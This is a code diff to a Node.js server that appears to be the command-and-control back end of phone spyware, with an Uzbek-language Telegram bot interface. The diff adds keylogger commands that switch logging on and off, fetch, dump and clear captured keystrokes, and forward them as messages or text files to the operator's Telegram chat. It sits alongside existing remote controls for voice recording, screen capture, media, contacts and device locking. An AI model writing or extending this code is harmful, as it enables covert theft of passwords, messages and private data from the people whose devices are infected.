@@ -121,7 +121,7 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
-    // allapps -> ilova tanlash tugmalari (agar kutilayotgan amal bo'lsa)
+    // allapps -> ilova tanlash tugmalari
     if (command === 'allapps') {
       const pend = pendingAppAction.get(chatId);
       if (pend && pend.deviceId === dev.deviceId) {
@@ -172,6 +172,42 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
+    // keylog_dump -> text/plain fayl
+    if (command === 'keylog_dump') {
+      if (text.startsWith('DATA:text/plain:')) {
+        const base64 = text.slice('DATA:text/plain:'.length);
+        const buffer = Buffer.from(base64, 'base64');
+        await bot.sendDocument(chatId, buffer, {
+          caption: `🔑 Keylogger yozuvlari\n📱 ${dev.model}`,
+          filename: `keylog_${dev.deviceId.slice(-6)}_${Date.now()}.txt`
+        });
+      } else {
+        await bot.sendMessage(chatId, `🔑 Keylogger dump: ${text.slice(0, 3500)}`);
+      }
+      return res.json({ ok: true });
+    }
+
+    // keylog_get -> maxsus format
+    if (command === 'keylog_get') {
+      const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
+      await bot.sendMessage(chatId, `🔑 KEYLOGGER\n📱 ${dev.deviceId} (${dev.model})\n──────────\n${preview}`);
+      return res.json({ ok: true });
+    }
+
+    // keylog_on / keylog_off -> maxsus format
+    if (command === 'keylog_on' || command === 'keylog_off') {
+      const emoji = command === 'keylog_on' ? '🔓' : '🔒';
+      await bot.sendMessage(chatId, `${emoji} ${text}`);
+      return res.json({ ok: true });
+    }
+
+    // diag -> diagnostika maxsus format
+    if (command === 'diag') {
+      const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
+      await bot.sendMessage(chatId, `🩺 DIAGNOSTIKA\n📱 ${dev.deviceId} (${dev.model})\n──────────\n${preview}`);
+      return res.json({ ok: true });
+    }
+
     await sendToTelegram(chatId, dev, text, mime);
     res.json({ ok: true });
   } catch (e) { res.status(500).json({ ok: false, error: e.message }); }
@@ -179,16 +215,21 @@ app.post('/api/report', async (req, res) => {
 
 async function sendToTelegram(chatId, dev, text, mime) {
   const header = `📱 ${dev.deviceId} (${dev.model})`;
-  const isMedia = mime && (mime.startsWith('image/') || mime.startsWith('audio/')) && text.startsWith('DATA:');
+  const isMedia = mime && (mime.startsWith('image/') || mime.startsWith('audio/') || mime === 'text/plain') && text.startsWith('DATA:');
 
   if (isMedia) {
     try {
-      const base64 = text.split(':').slice(2).join(':');
+      const first = text.indexOf(':');
+      const second = text.indexOf(':', first + 1);
+      const base64 = text.slice(second + 1);
       const buffer = Buffer.from(base64, 'base64');
+
       if (mime.startsWith('image/')) {
         await bot.sendPhoto(chatId, buffer, { caption: header, filename: `photo_${Date.now()}.jpg` });
-      } else {
+      } else if (mime.startsWith('audio/')) {
         await bot.sendAudio(chatId, buffer, { caption: header, filename: `audio_${Date.now()}.m4a`, title: 'Recording' });
+      } else {
+        await bot.sendDocument(chatId, buffer, { caption: header, filename: `file_${Date.now()}.txt` });
       }
       return;
     } catch (e) {
@@ -235,6 +276,7 @@ function deviceHomeMenu(deviceId) {
       [B("🎙 Ovoz", `dmenu:${deviceId}:aud`), B("📺 Ekran", `dmenu:${deviceId}:scr`)],
       [B("🖼 Media", `dmenu:${deviceId}:med`), B("📍 Aloqa", `dmenu:${deviceId}:com`)],
       [B("⚙️ Boshqaruv", `dmenu:${deviceId}:ctl`), B("🔐 Xavfsizlik", `dmenu:${deviceId}:sec`)],
+      [B("🔑 Keylogger", `dmenu:${deviceId}:key`), B("🩺 Diagnostika", `dmenu:${deviceId}:sys`)],
       [B("⬅️ Qurilmalar", 'menu:devices')]
     ]
   };
@@ -305,6 +347,19 @@ function sectionKeyboard(section, deviceId) {
         [B("🔒 Qulflash", r('lock')), B("🔄 Qayta yuklash", r('reboot'))],
         [B("🚀 Ilovani ochish", `appreq:${deviceId}:launch`)],
         [B("🚫 Ilovani bloklash", `appreq:${deviceId}:block`), B("✅ Blokdan chiqarish", `appreq:${deviceId}:unblock`)],
+        [back]
+      ];
+    case 'key':
+      return [
+        [B("🔓 Yoqish", r('keylog_on')), B("🔒 O'chirish", r('keylog_off'))],
+        [B("📋 Yozuvlarni olish", r('keylog_get'))],
+        [B("💾 Faylga saqlash", r('keylog_dump'))],
+        [B("🗑 Tozalash", r('keylog_clear'))],
+        [back]
+      ];
+    case 'sys':
+      return [
+        [B("🩺 Diagnostika", r('diag'))],
         [back]
       ];
     default:
